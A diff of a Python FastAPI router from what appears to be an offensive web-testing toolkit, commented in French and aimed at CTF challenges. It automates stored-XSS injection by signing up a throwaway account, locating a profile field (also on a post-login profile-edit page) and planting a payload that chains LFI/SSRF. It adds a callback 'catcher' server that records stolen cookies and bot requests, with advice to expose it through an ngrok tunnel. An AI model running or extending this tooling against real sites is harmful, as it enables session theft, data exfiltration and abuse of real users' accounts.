@@ -7,8 +7,12 @@ from __future__ import annotations
 
 import base64
 import html.parser
+import http.server
 import re
 import secrets
+import socketserver
+import threading
+import time
 import urllib.parse
 from pathlib import Path
 
@@ -1255,8 +1259,10 @@ async def xss_chain_auto(body: XssChainAutoBody):
     le site pour trouver tout seul le formulaire d'inscription (le plus
     riche en champs avec un mot de passe), celui de connexion, remplit un
     compte jetable, place le payload dans le premier champ "profil" trouvé
-    (ni login ni mot de passe), puis déclenche le formulaire de la page
-    `url` donnée (ou la recharge en GET si elle n'a pas de formulaire)."""
+    (ni login ni mot de passe) -- sur le formulaire d'inscription lui-même,
+    ou sinon sur une page de modification de profil séparée trouvée après
+    connexion -- puis déclenche le formulaire de la page `url` donnée (ou
+    la recharge en GET si elle n'a pas de formulaire)."""
     if not body.lfi_path and not body.ssrf_url:
         raise HTTPException(400, "donne lfi_path ou ssrf_url")
 
@@ -1296,18 +1302,15 @@ async def xss_chain_auto(body: XssChainAutoBody):
         signup_form = auth_forms[0]
         login_form = next(f for f in auth_forms if f["page_url"] != signup_form["page_url"])
 
-        profile_field = next(
-            (i["name"] for i in signup_form["inputs"]
-             if (i.get("type") or "text").lower() not in _SKIP_INPUT_TYPES
-             and not _PASSWORD_FIELD_RE.search(i["name"]) and not _LOGINLIKE_FIELD_RE.search(i["name"])),
-            None,
-        )
-        if profile_field is None:
-            raise HTTPException(
-                400,
-                f"formulaire d'inscription trouvé ({signup_form['action']}) mais aucun champ \"profil\" "
-                "(autre que login/mot de passe) pour y placer le payload -- utilise la chaîne manuelle.",
+        def _find_profile_field(form: dict) -> str | None:
+            return next(
+                (i["name"] for i in form["inputs"]
+                 if (i.get("type") or "text").lower() not in _SKIP_INPUT_TYPES
+                 and not _PASSWORD_FIELD_RE.search(i["name"]) and not _LOGINLIKE_FIELD_RE.search(i["name"])),
+                None,
             )
+
+        profile_field = _find_profile_field(signup_form)
 
         payload = _build_xss_chain_payload(body.lfi_path, body.ssrf_url)
         payload_encoded = urllib.parse.quote_plus(payload)
@@ -1326,7 +1329,8 @@ async def xss_chain_auto(body: XssChainAutoBody):
             return o
 
         signup_overrides = _login_pass_overrides(signup_form)
-        signup_overrides[profile_field] = payload_encoded
+        if profile_field:
+            signup_overrides[profile_field] = payload_encoded
         login_overrides = _login_pass_overrides(login_form)
 
         results = []
@@ -1344,6 +1348,43 @@ async def xss_chain_auto(body: XssChainAutoBody):
 
         await _submit(signup_form, _build_form_data(signup_form, signup_overrides))
         await _submit(login_form, _build_form_data(login_form, login_overrides))
+
+        profile_form = None
+        if profile_field is None:
+            # l'inscription n'a que login+mdp -- très courant que le champ
+            # "profil" (nom, bio, signature...) soit en fait sur une page à
+            # part ("modifier mon profil"), visible seulement une fois
+            # connecté : on cherche maintenant, avec la session de connexion
+            # déjà établie, au lieu d'abandonner tout de suite.
+            resp_home, _, _ = await web_tools.send_request(client, body.url, "GET", None, None, None)
+            post_login_urls = set(candidate_urls)
+            post_login_urls.update(root + p for p in _SINK_GUESS_PATHS)
+            if resp_home is not None:
+                post_login_urls.update(_same_origin_links(resp_home.text, body.url))
+            resp_root, _, _ = await web_tools.send_request(client, root, "GET", None, None, None)
+            if resp_root is not None:
+                post_login_urls.update(_same_origin_links(resp_root.text, root))
+            excluded = {signup_form["page_url"], login_form["page_url"], body.url}
+            for cu in post_login_urls:
+                if cu in excluded:
+                    continue
+                for f in await _fetch_forms(client, cu):
+                    field = _find_profile_field(f)
+                    if field:
+                        profile_form, profile_field = f, field
+                        break
+                if profile_form:
+                    break
+            if profile_form is not None:
+                await _submit(profile_form, _build_form_data(profile_form, {profile_field: payload_encoded}))
+            else:
+                raise HTTPException(
+                    400,
+                    f"formulaire d'inscription trouvé ({signup_form['action']}) mais aucun champ \"profil\" "
+                    "dedans, et aucune page séparée de modification de profil trouvée après connexion -- "
+                    "utilise la chaîne manuelle ci-dessus.",
+                )
+
         if sink_form is not None:
             last_resp = await _submit(sink_form, _build_form_data(sink_form, {}))
         else:
@@ -1352,10 +1393,104 @@ async def xss_chain_auto(body: XssChainAutoBody):
 
     out = _finalize_chain_result(last_resp, payload, results)
     out["discovery"] = {
-        "signup_form": {"action": signup_form["action"], "method": signup_form["method"], "profile_field_used": profile_field},
+        "signup_form": {"action": signup_form["action"], "method": signup_form["method"]},
+        "profile_form": ({"action": profile_form["action"], "method": profile_form["method"], "profile_field_used": profile_field}
+                          if profile_form else {"note": "champ profil pris directement dans le formulaire d'inscription",
+                                                 "profile_field_used": profile_field}),
         "login_form": {"action": login_form["action"], "method": login_form["method"]},
         "sink_form": ({"action": sink_form["action"], "method": sink_form["method"]} if sink_form
                        else {"note": "pas de formulaire sur cette page -- relue en GET après connexion"}),
         "generated_login": login_val,
     }
     return out
+
+
+# ── Catcher : XSS vers bot admin / exfiltration (cookie, SSRF...) ─────────
+# Beaucoup de challenges XSS en CTF ne passent pas par un export PDF mais
+# par un "bot admin" qui visite une URL qu'on lui signale -- il faut alors
+# un endpoit qui RECOIT la requête du bot (cookie volé, requête SSRF...),
+# pas juste une sonde de réflexion. Limite assumée : ça ne marche tel quel
+# que si la cible peut atteindre cette machine (réseau local, ou un tunnel
+# ngrok/serveo pointé dessus pour une cible distante) -- inventer un service
+# de tunnel public serait trompeur, donc ce n'est pas automatisé plus loin.
+_CATCHERS: dict[str, dict] = {}
+
+
+class _CatcherHandler(http.server.BaseHTTPRequestHandler):
+    def log_message(self, *a):
+        pass
+
+    def _capture(self, method: str):
+        cid = self.server.catcher_id  # type: ignore[attr-defined]
+        length = int(self.headers.get("Content-Length", 0) or 0)
+        body = self.rfile.read(length).decode(errors="replace") if length else ""
+        hit = {
+            "time": time.time(), "method": method, "path": self.path,
+            "client": self.client_address[0], "headers": dict(self.headers.items()), "body": body,
+        }
+        _CATCHERS.get(cid, {}).setdefault("hits", []).append(hit)
+        resp = b"ok"
+        self.send_response(200)
+        self.send_header("Content-Length", str(len(resp)))
+        self.end_headers()
+        self.wfile.write(resp)
+
+    def do_GET(self):
+        self._capture("GET")
+
+    def do_POST(self):
+        self._capture("POST")
+
+
+class _CatcherServer(socketserver.ThreadingTCPServer):
+    allow_reuse_address = True
+    daemon_threads = True
+
+
+@router.post("/catcher/start")
+def catcher_start():
+    """Démarre un petit serveur local qui enregistre toute requête reçue --
+    sert de cible pour un payload XSS/SSRF qui doit "appeler chez soi"
+    (exfiltration de cookie, requête d'un bot admin...). Ne marche tel quel
+    que si la cible peut atteindre cette machine (réseau local) ; pour une
+    cible distante, pointe un tunnel (ngrok, serveo...) vers le port renvoyé
+    et donne SON URL publique comme URL à signaler -- /catcher/poll marche
+    pareil quel que soit le chemin suivi par la requête."""
+    cid = secrets.token_hex(6)
+    srv = _CatcherServer(("0.0.0.0", 0), _CatcherHandler)
+    srv.catcher_id = cid  # type: ignore[attr-defined]
+    port = srv.server_address[1]
+    t = threading.Thread(target=srv.serve_forever, daemon=True)
+    t.start()
+    _CATCHERS[cid] = {"server": srv, "thread": t, "port": port, "hits": []}
+    return {
+        "catcher_id": cid,
+        "local_url": f"http://127.0.0.1:{port}/",
+        "note": (f"Marche tel quel seulement si la cible peut atteindre cette machine (réseau local, "
+                 f"même hôte). Pour une cible distante (root-me, CTF en ligne), lance un tunnel vers ce "
+                 f"port (ex: ngrok http {port}) et utilise SON url publique comme URL à signaler -- "
+                 "garde ce catcher_id pour vérifier les requêtes reçues ensuite."),
+    }
+
+
+class CatcherIdBody(BaseModel):
+    catcher_id: str
+
+
+@router.post("/catcher/poll")
+def catcher_poll(body: CatcherIdBody):
+    """Renvoie toutes les requêtes reçues par ce catcher jusqu'ici (cookie
+    volé dans les en-têtes/le corps, IP du visiteur...)."""
+    c = _CATCHERS.get(body.catcher_id)
+    if c is None:
+        raise HTTPException(404, "catcher inconnu ou déjà arrêté")
+    return {"hits": c["hits"], "count": len(c["hits"])}
+
+
+@router.post("/catcher/stop")
+def catcher_stop(body: CatcherIdBody):
+    c = _CATCHERS.pop(body.catcher_id, None)
+    if c is None:
+        raise HTTPException(404, "catcher inconnu ou déjà arrêté")
+    c["server"].shutdown()
+    return {"stopped": True, "hits_captured": len(c["hits"])}
